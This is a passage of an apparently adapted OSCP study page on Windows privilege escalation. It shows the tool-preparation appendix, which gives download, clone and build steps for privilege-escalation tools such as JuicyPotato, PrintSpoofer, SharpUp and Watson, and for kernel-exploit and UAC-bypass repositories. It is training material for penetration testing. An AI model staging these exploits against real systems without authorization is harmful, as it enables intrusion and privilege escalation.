+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">sudo</span><span style="color:#032F62"> apt</span><span style="color:#032F62"> install</span><span style="color:#032F62"> gh</span></span>
+<span class="line"><span style="color:#6F42C1">gh</span><span style="color:#032F62"> auth</span><span style="color:#032F62"> login</span></span>
+<span class="line"><span style="color:#6F42C1">gh</span><span style="color:#032F62"> auth</span><span style="color:#032F62"> setup-git</span></span>
+<span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/ArmaanLeg3nd/OSCP-Exploitation-Reference.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/OSCP-Exploitation-Reference"</span></span>
+<span class="line"><span style="color:#6F42C1">mkdir</span><span style="color:#005CC5"> -p</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/native/scripts"</span></span>
+<span class="line"><span style="color:#6F42C1">cp</span><span style="color:#005CC5"> -a</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/OSCP-Exploitation-Reference/scripts/ad-map"</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/native/scripts/"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/native/scripts/ad-map/ADMap.psm1"</span></span>
+<span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/native/scripts/ad-map/Invoke-ADMap.ps1"</span></span>
+<span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/native/scripts/ad-map/Get-HostSurface.ps1"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Seatbelt", "stage": "windows", "tier": "optional", "packages": []} -->
+<details id="note-option-12">
+<summary>Prepare Seatbelt</summary>
+<p><a id="setup-seatbelt"></a></p>
+<p>Windows .NET build required. A source checkout is not a runnable Seatbelt.exe. Use a Windows Developer Command Prompt with MSBuild and the project's .NET Framework targeting pack; build Release, then transfer its output and dependencies to Kali. <a href="https://github.com/GhostPack/Seatbelt">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/GhostPack/Seatbelt.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Seatbelt"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Seatbelt/Seatbelt.sln"</span></span>
+</code></pre>
+<p>On the Windows build machine, clone the same upstream project and run from its directory:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">MSBuild.exe Seatbelt.sln /p:Configuration=Release</span></span>
+</code></pre>
+<p>Inspect the build output directory for the executable and required DLL/config files. Copy that complete output into <code>~/oscp/tools/artifacts/windows/Seatbelt/</code> on Kali using the existing transfer procedure. A modern <code>dotnet build</code> on Kali is not assumed to support these legacy .NET Framework projects.</p>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "SharpUp", "stage": "windows", "tier": "optional", "packages": [], "usage": "first-pass-choose-a-finding-to-verify"} -->
+<details id="note-option-13">
+<summary>Prepare SharpUp</summary>
+<p><a id="setup-sharpup"></a></p>
+<p>Windows .NET build required. A source checkout is not a runnable SharpUp.exe. Use a Windows Developer Command Prompt with MSBuild and the project's .NET Framework targeting pack; build Release, then transfer its output and dependencies to Kali. <a href="https://github.com/GhostPack/SharpUp">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/GhostPack/SharpUp.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/SharpUp"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/SharpUp/SharpUp.sln"</span></span>
+</code></pre>
+<p>On the Windows build machine, clone the same upstream project and run from its directory:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">MSBuild.exe SharpUp.sln /p:Configuration=Release</span></span>
+</code></pre>
+<p>Inspect the build output directory for the executable and required DLL/config files. Copy that complete output into <code>~/oscp/tools/artifacts/windows/SharpUp/</code> on Kali using the existing transfer procedure. A modern <code>dotnet build</code> on Kali is not assumed to support these legacy .NET Framework projects.</p>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Watson", "stage": "windows", "tier": "optional", "packages": [], "usage": "windows-exploit-suggester"} -->
+<details id="note-option-14">
+<summary>Prepare Watson</summary>
+<p><a id="setup-watson"></a></p>
+<p>Windows .NET build required. A source checkout is not a runnable Watson.exe. Use a Windows Developer Command Prompt with MSBuild and the project's .NET Framework targeting pack; build Release, then transfer its output and dependencies to Kali. Watson additionally supports only its documented legacy OS builds. <a href="https://github.com/rasta-mouse/Watson">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/rasta-mouse/Watson.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Watson"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Watson/Watson.sln"</span></span>
+</code></pre>
+<p>On the Windows build machine, clone the same upstream project and run from its directory:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="cmd"><code><span class="line"><span style="color:#24292E">MSBuild.exe Watson.sln /p:Configuration=Release</span></span>
+</code></pre>
+<p>Inspect the build output directory for the executable and required DLL/config files. Copy that complete output into <code>~/oscp/tools/artifacts/windows/Watson/</code> on Kali using the existing transfer procedure. A modern <code>dotnet build</code> on Kali is not assumed to support these legacy .NET Framework projects.</p>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "PrintSpoofer", "stage": "windows", "tier": "optional", "packages": []} -->
+<details id="note-option-15">
+<summary>Prepare PrintSpoofer</summary>
+<p><a id="setup-printspoofer"></a></p>
+<p>Conditional legacy Windows path. Select PrintSpoofer32.exe for x86; obtaining the binary does not establish compatible OS, spooler state or token rights. <a href="https://github.com/itm4n/PrintSpoofer">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x64/PrintSpoofer.exe"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x64/PrintSpoofer.exe"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "JuicyPotato", "stage": "windows", "tier": "optional", "packages": []} -->
+<details id="note-option-16">
+<summary>Prepare JuicyPotato</summary>
+<p><a id="setup-juicypotato"></a></p>
+<p>Conditional legacy Windows path. Verify the PE architecture and compatible CLSID/OS before target delivery; do not treat it as a universal escalation utility. <a href="https://github.com/ohpe/juicy-potato">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://github.com/ohpe/juicy-potato/releases/download/v0.1/JuicyPotato.exe</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x64/JuicyPotato.exe"</span></span>
+<span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://raw.githubusercontent.com/ohpe/juicy-potato/master/CLSID/GetCLSID.ps1</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/GetCLSID.ps1"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x64/JuicyPotato.exe"</span></span>
+<span class="line"><span style="color:#005CC5">test</span><span style="color:#005CC5"> -s</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/GetCLSID.ps1"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "PsExec (Sysinternals)", "stage": "windows", "tier": "optional", "packages": [], "usage": "from-admin-to-system"} -->
+<details id="note-option-17">
+<summary>Prepare PsExec (Sysinternals)</summary>
+<p><a id="setup-psexec-sysinternals"></a></p>
+<p>Windows native utility. Keep the official distribution/EULA and select the matching architecture; use requires the permissions in the owning procedure. <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/psexec">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://download.sysinternals.com/files/PSTools.zip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/PSTools.zip"</span></span>
+<span class="line"><span style="color:#6F42C1">unzip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/PSTools.zip"</span><span style="color:#005CC5"> -d</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/pstools"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/pstools/PsExec64.exe"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Windows kernel exploit collection", "stage": "references", "tier": "optional", "packages": [], "usage": "finding-kernel-exploits"} -->
+<details id="note-option-18">
+<summary>Prepare Windows kernel exploit collection</summary>
+<p><a id="setup-windows-kernel-exploit-collection"></a></p>
+<p>Source/reference collection, not a general tool installation. Obtain only when the owning technique is applicable. Read the selected PoC requirements and build/runtime instructions; no exploit is executed by this checkout. <a href="https://github.com/SecWiki/windows-kernel-exploits">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/SecWiki/windows-kernel-exploits.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/windows-kernel-exploits"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#005CC5"> -C</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/windows-kernel-exploits"</span><span style="color:#032F62"> rev-parse</span><span style="color:#005CC5"> --short</span><span style="color:#032F62"> HEAD</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Token privilege research", "stage": "references", "tier": "optional", "packages": [], "usage": "user-privileges"} -->
+<details id="note-option-19">
+<summary>Prepare Token privilege research</summary>
+<p><a id="setup-token-privilege-research"></a></p>
+<p>Source/reference collection, not a general tool installation. Obtain only when the owning technique is applicable. Read the selected PoC requirements and build/runtime instructions; no exploit is executed by this checkout. <a href="https://github.com/hatRiot/token-priv">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/hatRiot/token-priv.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/token-priv"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#005CC5"> -C</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/token-priv"</span><span style="color:#032F62"> rev-parse</span><span style="color:#005CC5"> --short</span><span style="color:#032F62"> HEAD</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "EventViewer-UACBypass", "stage": "references", "tier": "optional", "packages": []} -->
+<details id="note-option-20">
+<summary>Prepare EventViewer-UACBypass</summary>
+<p><a id="setup-eventviewer-uacbypass"></a></p>
+<p>Source/reference collection, not a general tool installation. Obtain only when the owning technique is applicable. Read the selected PoC requirements and build/runtime instructions; no exploit is executed by this checkout. <a href="https://github.com/CsEnox/EventViewer-UACBypass">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/CsEnox/EventViewer-UACBypass.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/EventViewer-UACBypass"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#005CC5"> -C</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/EventViewer-UACBypass"</span><span style="color:#032F62"> rev-parse</span><span style="color:#005CC5"> --short</span><span style="color:#032F62"> HEAD</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "PuTTY / Plink", "stage": "kali", "tier": "optional", "packages": ["putty-tools"], "usage": "port-forwarding"} -->
+<details id="note-option-21">
+<summary>Prepare PuTTY / Plink</summary>
+<p><a id="setup-putty-plink"></a></p>
+<p>putty-tools supplies the Kali CLI; the existing Windows example uses the separately bundled windows-binaries artifact. Check its PE architecture/age before use; these are different platform binaries. <a href="https://www.chiark.greenend.org.uk/~sgtatham/putty/">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">sudo</span><span style="color:#032F62"> apt</span><span style="color:#032F62"> install</span><span style="color:#032F62"> putty-tools</span></span>
+<span class="line"><span style="color:#6F42C1">cp</span><span style="color:#032F62"> /usr/share/windows-resources/binaries/plink.exe</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x86/plink.exe"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">plink</span><span style="color:#005CC5"> -V</span></span>
+<span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/x86/plink.exe"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Process Monitor", "stage": "windows", "tier": "optional", "packages": [], "usage": "dll-hijacking"} -->
+<details id="note-option-22">
+<summary>Prepare Process Monitor</summary>
+<p><a id="setup-process-monitor"></a></p>
+<p>Optional Windows GUI diagnostic tool requiring the appropriate administrator/driver access. The current release supports Windows 11 / Server 2019 and newer; do not assume it runs on the legacy Windows 7 example. Select a vendor-supported compatible build or use the existing manual checks. <a href="https://learn.microsoft.com/en-us/sysinternals/downloads/procmon">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">curl</span><span style="color:#005CC5"> -fL</span><span style="color:#032F62"> https://download.sysinternals.com/files/ProcessMonitor.zip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/ProcessMonitor.zip"</span></span>
+<span class="line"><span style="color:#6F42C1">unzip</span><span style="color:#005CC5"> -o</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/downloads/ProcessMonitor.zip"</span><span style="color:#005CC5"> -d</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/procmon"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">file</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/artifacts/windows/procmon/Procmon64.exe"</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-setup {"name": "Hot Potato", "stage": "references", "tier": "optional", "packages": []} -->
+<details id="note-option-23">
+<summary>Prepare Hot Potato</summary>
+<p><a id="setup-hot-potato"></a></p>
+<p>Historical general-lab source only. This technique uses spoofing/relay and is outside the current exam baseline. This checkout does not build, stage or run potato.exe. Read the selected source/build requirements only for an independently authorized compatible lab. <a href="https://github.com/foxglovesec/Potato">Upstream</a>.</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#032F62"> clone</span><span style="color:#005CC5"> --depth</span><span style="color:#005CC5"> 1</span><span style="color:#032F62"> https://github.com/foxglovesec/Potato.git</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Potato"</span></span>
+</code></pre>
+<p>Check on Kali:</p>
+<pre class="astro-code github-light" style="background-color:#fff;color:#24292e; overflow-x: auto;" tabindex="0" data-language="bash"><code><span class="line"><span style="color:#6F42C1">git</span><span style="color:#005CC5"> -C</span><span style="color:#032F62"> "</span><span style="color:#24292E">$HOME</span><span style="color:#032F62">/oscp/tools/repos/Potato"</span><span style="color:#032F62"> rev-parse</span><span style="color:#005CC5"> --short</span><span style="color:#032F62"> HEAD</span></span>
+</code></pre>
+</details>
+<!-- /tool-setup -->
+<!-- tool-preparation-end --></article><footer>Adapted from <a href="https://github.com/Astaruf/OSCP-notes">NSTSec OSCP notes</a> · November 15, 2026 snapshot</footer></main><aside id="page-toc" aria-label="On this page"><strong>On this page</strong><nav aria-label="Current page contents"><a class="toc-parent" href="#first-pass-choose-a-finding-to-verify">First pass: choose a finding to verify</a><a class="toc-parent" href="#automated-first-pass-winpeas">Automated first pass: winPEAS</a><a class="toc-parent" href="#privesccheck-alternative-permissionconfiguration-assessment">PrivescCheck: alternative permission/configuration assessment</a><a class="toc-parent" href="#seatbelt-retain-focused-user-artifact-checks">Seatbelt: retain focused user-artifact checks</a><a class="toc-parent" href="#accesschk-validate-the-exact-object">AccessChk: validate the exact object</a><a class="toc-parent" href="#from-admin-to-system">From ADMIN to SYSTEM</a><a class="toc-parent" href="#finding-kernel-exploits">Finding Kernel Exploits</a><a class="toc-child" href="#windows-exploit-suggester">Windows Exploit Suggester</a><a class="toc-parent" href="#service-exploits">Service Exploits</a><a class="toc-child" href="#insecure-service-permissions">Insecure Service Permissions</a><a class="toc-child" href="#unquoted-service-path">Unquoted Service Path</a><a class="toc-child" href="#weak-registry-permissions">Weak Registry Permissions</a><a class="toc-child" href="#insecure-service-executables">Insecure Service Executables</a><a class="toc-child" href="#dll-hijacking">DLL Hijacking</a><a class="toc-parent" href="#registry-exploits-">Registry Exploits </a><a class="toc-child" href="#autoruns">AutoRuns</a><a class="toc-child" href="#alwaysinstallelevated">AlwaysInstallElevated</a><a class="toc-parent" href="#passwords">Passwords</a><a class="toc-child" href="#saved-credentials">Saved Credentials</a><a class="toc-child" href="#searching-for-configuration-files">Searching for Configuration Files</a><a class="toc-child" href="#samsystem-files">SAM/SYSTEM Files</a><a class="toc-child" href="#passing-the-hash">Passing the Hash</a><a class="toc-parent" href="#scheduled-tasks">Scheduled Tasks</a><a class="toc-parent" href="#insecure-gui-apps-citrix-method">Insecure GUI Apps (Citrix Method)</a><a class="toc-parent" href="#startup-apps">Startup Apps</a><a class="toc-parent" href="#installed-applications">Installed Applications</a><a class="toc-parent" href="#hot-potato">Hot Potato</a><a class="toc-parent" href="#service-accounts-rotten-potato--juicy-potato">Service Accounts (Rotten Potato / Juicy Potato)</a><a class="toc-child" href="#rotten-potato">Rotten Potato</a><a class="toc-child" href="#juicy-potato">Juicy Potato</a><a class="toc-child" href="#seimpersonateprivilege">SeImpersonatePrivilege</a><a class="toc-parent" href="#port-forwarding">Port Forwarding</a><a class="toc-parent" href="#getsystem-named-pipes--token-duplication">getsystem (Named Pipes &amp; Token Duplication)</a><a class="toc-child" href="#access-tokens">Access Tokens</a><a class="toc-child" href="#token-duplication">Token Duplication</a><a class="toc-child" href="#named-pipes">Named Pipes</a><a class="toc-child" href="#getsystem">getsystem</a><a class="toc-parent" href="#user-privileges">User Privileges</a><a class="toc-child" href="#seassignprimarytokenprivilege">SeAssignPrimaryTokenPrivilege</a><a class="toc-child" href="#sebackupprivilege">SeBackupPrivilege</a><a class="toc-child" href="#serestoreprivilege">SeRestorePrivilege</a><a class="toc-child" href="#setakeownershipprivilege">SeTakeOwnershipPrivilege</a><a class="toc-child" href="#other-privileges-more-advanced">Other Privileges (More Advanced)</a><a class="toc-parent" href="#uac-bypass">UAC BYPASS</a><a class="toc-child" href="#eventviewer-uacbypass">EventViewer-UACBypass</a><a class="toc-parent" href="#prepare-tools-used-on-this-page">Prepare tools used on this page</a></nav></aside><script id="notes-search-data" type="application/json">[]</script><script type="module" src="/_assets/_...slug_.astro_astro_type_script_index_0_lang.CtB7WiB5.js"></script><script type="module" src="/_assets/_...slug_.astro_astro_type_script_index_1_lang.Bi3_sV7y.js"></script><script>
+    for (const block of document.querySelectorAll('article pre')) {
+      const code = block.querySelector('code');
+      if (!code) continue;
+      const button = document.createElement('button');
+      button.className = 'copy-command';
+      button.type = 'button';
+      button.textContent = 'Copy';
+      button.setAttribute('aria-label', 'Copy command block');
+      button.addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(code.innerText);
+          button.textContent = 'Copied';
+          window.setTimeout(() => { button.textContent = 'Copy'; }, 1600);
+        } catch {
+          button.textContent = 'Select text';
+          window.setTimeout(() => { button.textContent = 'Copy'; }, 1600);
+        }
+      });
+      block.append(button);
+    }
+  </script></body></html>
